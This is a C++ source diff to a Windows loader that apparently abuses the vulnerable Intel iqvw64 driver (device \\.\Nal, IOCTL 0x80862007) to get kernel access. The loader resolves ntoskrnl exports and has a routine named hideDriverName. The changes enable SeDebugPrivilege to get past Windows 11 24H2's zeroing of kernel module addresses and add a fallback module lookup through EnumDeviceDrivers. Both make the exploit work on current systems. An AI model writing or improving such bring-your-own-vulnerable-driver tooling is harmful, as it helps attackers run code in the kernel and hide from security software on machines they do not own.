@@ -26,8 +26,11 @@ const wchar_t kDevicePath[] = L"\\\\.\\Nal";
 const wchar_t kServicesKey[] = L"SYSTEM\\CurrentControlSet\\Services\\";
 constexpr DWORD kIoctlIqvw64 = 0x80862007;
 constexpr uint32_t kTagEtwB = 0x42777445; /* "EtwB" */
-constexpr uint32_t kStatusInfoLengthMismatch = 0xC0000004u;
 constexpr uint32_t kStatusSuccess = 0;
+constexpr uint32_t kStatusInfoLengthMismatch = 0xC0000004u;
+constexpr uint32_t kStatusBufferTooSmall = 0xC0000023u;
+constexpr ULONG kSystemModuleInformation = 11;
+constexpr ULONG kSystemExtendedHandleInformation = 64;
 
 using NtLoadDriverFn = NTSTATUS(NTAPI *)(PUNICODE_STRING);
 using NtUnloadDriverFn = NTSTATUS(NTAPI *)(PUNICODE_STRING);
@@ -133,6 +136,19 @@ bool iequalsAscii(const char *a, const char *b)
     return *a == 0 && *b == 0;
 }
 
+bool isBufferStatus(NTSTATUS status)
+{
+    uint32_t value = (uint32_t)status;
+    return value == kStatusInfoLengthMismatch || value == kStatusBufferTooSmall;
+}
+
+std::string statusHex(NTSTATUS status)
+{
+    char buf[16];
+    std::snprintf(buf, sizeof(buf), "0x%08lx", (unsigned long)(uint32_t)status);
+    return buf;
+}
+
 bool enableLoadDriverPrivilege(const Ntdll &nt)
 {
     LUID luid{};
@@ -141,6 +157,36 @@ bool enableLoadDriverPrivilege(const Ntdll &nt)
     }
     BOOLEAN old = FALSE;
     return nt.rtl_adjust_privilege((ULONG)luid.LowPart, TRUE, FALSE, &old) == 0;
+}
+
+/* Windows 11 24H2+ zeroes every module ImageBase returned by
+   SystemModuleInformation (and EnumDeviceDrivers) unless SeDebugPrivilege is
+   enabled in the calling token; an elevated token holds it disabled by
+   default. */
+bool enableDebugPrivilege(const Ntdll &nt)
+{
+    HANDLE token = nullptr;
+    if (OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &token)) {
+        LUID luid{};
+        if (LookupPrivilegeValueW(nullptr, L"SeDebugPrivilege", &luid)) {
+            TOKEN_PRIVILEGES tp{};
+            tp.PrivilegeCount = 1;
+            tp.Privileges[0].Luid = luid;
+            tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+            SetLastError(ERROR_SUCCESS);
+            BOOL adjusted = AdjustTokenPrivileges(token, FALSE, &tp, sizeof(tp), nullptr, nullptr);
+            DWORD err = GetLastError();
+            CloseHandle(token);
+            if (adjusted && err == ERROR_SUCCESS) return true;
+        } else {
+            CloseHandle(token);
+        }
+    }
+    if (nt.rtl_adjust_privilege) {
+        BOOLEAN old = FALSE;
+        if (nt.rtl_adjust_privilege(20 /* SeDebugPrivilege */, TRUE, FALSE, &old) == 0) return true;
+    }
+    return false;
 }
 
 bool loadKernelService(const Ntdll &nt, const std::wstring &serviceName, const std::wstring &imagePath)
@@ -295,46 +341,144 @@ struct KernelApi {
     const Iqvw64 &io;
     uint64_t ntoskrnl = 0;
     mutable uint64_t ntAddAtom = 0;
+    mutable std::string lookupNote;
 
     explicit KernelApi(const Iqvw64 &i) : io(i) {}
 
     uint64_t findModule(const std::string &moduleName) const
     {
+        lookupNote.clear();
+        uint64_t base = findModuleInList(moduleName);
+        if (base) return base;
+        std::string listNote = lookupNote;
+        base = findModuleByEnumDeviceDrivers(moduleName);
+        if (base) {
+            lookupNote.clear();
+            return base;
+        }
+        if (!listNote.empty() && !lookupNote.empty()) lookupNote = listNote + "; " + lookupNote;
+        else if (lookupNote.empty()) lookupNote = listNote;
+        return 0;
+    }
+
+    uint64_t findModuleInList(const std::string &moduleName) const
+    {
         Ntdll nt;
         auto query = nt.nt_query_system_information;
-        if (!query) return 0;
+        if (!query) {
+            lookupNote = "NtQuerySystemInformation is unavailable";
+            return 0;
+        }
         ULONG size = 0;
-        NTSTATUS st = query(11 /* SystemModuleInformation */, nullptr, 0, &size);
+        NTSTATUS st = query(kSystemModuleInformation, nullptr, 0, &size);
+        if (st != (NTSTATUS)kStatusSuccess && !isBufferStatus(st)) {
+            lookupNote = "module list query failed (" + statusHex(st) + ")";
+            return 0;
+        }
+        ULONG capacity = size;
+        if (capacity < 8 + WRAITH_MODULE_ENTRY_SIZE) capacity = 0x40000;
         for (int attempt = 0; attempt < 8; ++attempt) {
-            if (st != (NTSTATUS)kStatusInfoLengthMismatch || size == 0) return 0;
-            void *buffer = VirtualAlloc(nullptr, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-            if (!buffer) return 0;
-            st = query(11, buffer, size, &size);
-            if (st == (NTSTATUS)kStatusInfoLengthMismatch) {
+            void *buffer = VirtualAlloc(nullptr, capacity, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (!buffer) {
+                lookupNote = "module list allocation failed";
+                return 0;
+            }
+            ULONG returned = capacity;
+            st = query(kSystemModuleInformation, buffer, capacity, &returned);
+            if (isBufferStatus(st)) {
                 VirtualFree(buffer, 0, MEM_RELEASE);
+                ULONG next = returned > capacity ? returned : capacity * 2;
+                if (next <= capacity || next > 0x8000000u) {
+                    lookupNote = "module list query kept resizing";
+                    return 0;
+                }
+                capacity = next;
                 continue;
             }
             if (st < 0) {
                 VirtualFree(buffer, 0, MEM_RELEASE);
+                lookupNote = "module list query failed (" + statusHex(st) + ")";
                 return 0;
             }
             const uint8_t *base = static_cast<const uint8_t *>(buffer);
             uint32_t count = rd32(base);
-            uint64_t result = 0;
-            for (uint32_t i = 0; i < count; i++) {
-                const uint8_t *entry = base + 8 + (size_t)i * 0x128;
-                uint64_t imageBase = rd64(entry + 0x10);
-                uint16_t nameOffset = rd16(entry + 0x26);
-                const char *fullName = reinterpret_cast<const char *>(entry + 0x28);
-                if (iequalsAscii(fullName + nameOffset, moduleName.c_str())) {
-                    result = imageBase;
-                    break;
-                }
-            }
+            int zeroBase = 0;
+            uint64_t result = wraith_find_module_base(base, capacity, moduleName.c_str(), &zeroBase);
             VirtualFree(buffer, 0, MEM_RELEASE);
+            if (!result && zeroBase) {
+                lookupNote = std::to_string(count) +
+                             " modules listed but their ImageBase is zero (SeDebugPrivilege not enabled)";
+            } else if (!result) {
+                lookupNote = "not in the " + std::to_string(count) + " module system list";
+            }
             return result;
         }
+        lookupNote = "module list query kept resizing";
         return 0;
+    }
+
+    uint64_t findModuleByEnumDeviceDrivers(const std::string &moduleName) const
+    {
+        using EnumDriversFn = BOOL(WINAPI *)(LPVOID *, DWORD, LPDWORD);
+        using DriverBaseNameFn = DWORD(WINAPI *)(LPVOID, LPWSTR, DWORD);
+        HMODULE source = GetModuleHandleW(L"kernel32.dll");
+        EnumDriversFn enumerate =
+            source ? reinterpret_cast<EnumDriversFn>(GetProcAddress(source, "K32EnumDeviceDrivers")) : nullptr;
+        DriverBaseNameFn baseName = source ? reinterpret_cast<DriverBaseNameFn>(
+                                                 GetProcAddress(source, "K32GetDeviceDriverBaseNameW"))
+                                           : nullptr;
+        HMODULE psapi = nullptr;
+        if (!enumerate || !baseName) {
+            psapi = LoadLibraryW(L"psapi.dll");
+            if (psapi) {
+                if (!enumerate) {
+                    enumerate = reinterpret_cast<EnumDriversFn>(GetProcAddress(psapi, "EnumDeviceDrivers"));
+                }
+                if (!baseName) {
+                    baseName = reinterpret_cast<DriverBaseNameFn>(GetProcAddress(psapi, "GetDeviceDriverBaseNameW"));
+                }
+            }
+        }
+        if (!enumerate || !baseName) {
+            if (psapi) FreeLibrary(psapi);
+            lookupNote = "EnumDeviceDrivers is unavailable";
+            return 0;
+        }
+        DWORD needed = 0;
+        enumerate(nullptr, 0, &needed);
+        uint64_t result = 0;
+        if (needed >= sizeof(void *)) {
+            std::vector<void *> drivers(needed / sizeof(void *));
+            if (enumerate(drivers.data(), (DWORD)(drivers.size() * sizeof(void *)), &needed)) {
+                for (void *entry : drivers) {
+                    if (!entry) continue;
+                    wchar_t name[260] = {};
+                    if (!baseName(entry, name, 260)) continue;
+                    std::string narrow = paths::narrow(name);
+                    if (wraith_module_name_matches(narrow.c_str(), narrow.size(), moduleName.c_str())) {
+                        result = (uint64_t)(uintptr_t)entry;
+                        break;
+                    }
+                }
+                if (!result) {
+                    bool sawZero = false;
+                    for (void *entry : drivers) {
+                        if (!entry) {
+                            sawZero = true;
+                            break;
+                        }
+                    }
+                    lookupNote = sawZero ? "EnumDeviceDrivers returned zero bases"
+                                         : "not in the EnumDeviceDrivers list";
+                }
+            } else {
+                lookupNote = "EnumDeviceDrivers failed";
+            }
+        } else {
+            lookupNote = "EnumDeviceDrivers returned no drivers";
+        }
+        if (psapi) FreeLibrary(psapi);
+        return result;
     }
 
     uint64_t resolveExport(uint64_t moduleBase, const char *name) const
@@ -556,13 +700,13 @@ bool hideDriverName(const KernelApi &k, HANDLE device)
     auto query = nt.nt_query_system_information;
     if (!query) return false;
     ULONG size = 0;
-    NTSTATUS st = query(64 /* SystemExtendedHandleInformation */, nullptr, 0, &size);
+    NTSTATUS st = query(kSystemExtendedHandleInformation, nullptr, 0, &size);
     for (int attempt = 0; attempt < 8; ++attempt) {
-        if (st != (NTSTATUS)kStatusInfoLengthMismatch || size == 0) return false;
+        if (!isBufferStatus(st) || size == 0) return false;
         void *buffer = VirtualAlloc(nullptr, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
         if (!buffer) return false;
-        st = query(64, buffer, size, &size);
-        if (st == (NTSTATUS)kStatusInfoLengthMismatch) {
+        st = query(kSystemExtendedHandleInformation, buffer, size, &size);
+        if (isBufferStatus(st)) {
             VirtualFree(buffer, 0, MEM_RELEASE);
             continue;
         }
@@ -869,6 +1013,7 @@ struct VulnerableLoader::Impl {
     HANDLE device = INVALID_HANDLE_VALUE;
     uint64_t iqvw64Size = 0;
     uint64_t ntoskrnl = 0;
+    bool debugPrivilege = false;
     bool open = false;
 };
 
@@ -886,6 +1031,7 @@ bool VulnerableLoader::open(const std::string &driverPath, std::string *error)
     if (error) error->clear();
     if (isOpen()) return true;
     Impl &s = *impl_;
+    s.debugPrivilege = enableDebugPrivilege(s.nt);
 
     std::vector<uint8_t> iqvw64;
     if (!readWholeFile(driverPath, &iqvw64) || iqvw64.size() < 0x200) {
@@ -926,7 +1072,12 @@ bool VulnerableLoader::open(const std::string &driverPath, std::string *error)
         CloseHandle(s.device);
         s.device = INVALID_HANDLE_VALUE;
         unloadKernelService(s.nt, s.serviceName, s.tempPath);
-        if (error) *error = "vulnerable driver load failed (ntoskrnl not found)";
+        if (error) {
+            *error = "vulnerable driver load failed (ntoskrnl not found";
+            if (!k.lookupNote.empty()) *error += ": " + k.lookupNote;
+            if (!s.debugPrivilege) *error += "; SeDebugPrivilege could not be enabled";
+            *error += ")";
+        }
         return false;
     }
     uint8_t header[0x40] = {};
